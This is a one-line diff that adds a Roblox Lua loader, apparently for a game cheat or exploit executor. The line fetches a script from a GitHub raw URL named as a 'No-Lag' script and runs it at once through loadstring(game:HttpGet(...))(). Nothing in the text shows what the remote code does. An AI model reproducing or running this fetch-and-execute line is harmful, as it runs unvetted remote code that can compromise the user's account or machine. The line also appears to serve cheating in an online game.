@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/Keyless-free/No-Lag-Script-GAG2/refs/heads/main/No-Log.Lua-Script"))()
